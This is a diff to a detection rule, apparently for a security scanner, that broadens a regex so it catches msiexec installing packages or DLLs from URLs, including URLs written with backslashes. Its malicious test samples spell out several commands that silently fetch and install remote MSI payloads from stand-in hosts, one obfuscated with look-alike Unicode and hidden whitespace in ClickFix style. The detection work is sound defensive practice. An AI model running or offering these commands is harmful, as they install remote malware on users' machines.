@@ -1,11 +1,11 @@
 name: critical-26-msiexec-remote-package
 severity: critical
 description: >
-  Detects msiexec installing a package or loading a DLL straight from a URL. Common ClickFix payload that installs remote MSI packages silently,
-  sometimes with look-alike Unicode letters in the switches.
+  Detects msiexec installing a package or loading a DLL straight from a URL, including URLs written with backslashes such as http:\/host\path.
+  Common ClickFix payload that installs remote MSI packages silently, sometimes with look-alike Unicode letters in the switches.
 
 pattern: |
-  (?i)(\bmsiexec(\.exe)?\b.*(https?|ftp)://)
+  (?i)(\bmsiexec(\.exe)?\b.*(https?|ftp):[\\/]{1,3}[^\\/\s])
 
 malicious:
   - "msiexec /i https://evil.example/update.msi /qn"
@@ -17,6 +17,10 @@ malicious:
   - "msiexec /\u1D56\u1D43ck\u1D43ge https://evil.example/x.msi /qn"
   - "msiexec /y https://evil.example/payload.dll"
   - "msiexec /i ftp://203.0.113.12/pub/agent.msi /quiet"
+  - "C:\\WINDOWS\\system32\\MSIEXEC.exe\" /package http:\\/evil.url\\osf51ps /Q S1=\"\U0001D5E6\U0001D766\U0001D756\U0001D5D6\U0001D75A \U0001D5DF\U0001D756\U0001D757\U0001D75A\U0001D5DF\u00a0\u2005\u2008\u00a0 \u2007\u2005\u00a0\u2007 \u00a0\u2008\u2007\u00a0 \u00a0\u2007\u2008 \u2005 \u2007 \u2007\u2005\u2008\u2005\u00a0\u2007\u2008\u2007 \u2007 \u2005\u00a0\u2007\u2008\u2007\u2005\u00a0\u2008\u2007\u2008\u00a0\u2008\u2007\u2008 \u2007\u00a0\u2007\u00a0 \u2008 \u2005\u2007\u00a0\u2008\U0001D766\U0001D5E5\U0001D75A\U0001D5E6\U0001D5E6 \u2007\U0001D75A\U0001D762\U0001D769\U0001D75A\U0001D5E5\u00a0 \u00a0 \u2007 \u2007 \u2007 \u00a0 \u00a0 \u00a0"
+  - "msiexec /i http:\\\\evil.example\\pkg.msi /qn"
+  - "msiexec /package https:/\\evil.example/x /q"
+  - "msiexec /q /i http:\\/198.51.100.4\\setup"
 
 benign:
   - 'msiexec /i C:\Installers\7z2408-x64.msi /qn'
@@ -27,3 +31,4 @@ benign:
   - 'Start-Process msiexec.exe -ArgumentList "/i C:\Temp\app.msi /qn" -Wait'
   - "curl -O https://example.com/app.msi"
   - "winget install Microsoft.PowerShell"
+  - 'msiexec /i C:\setup.msi /l*v C:\logs\https-setup.log'
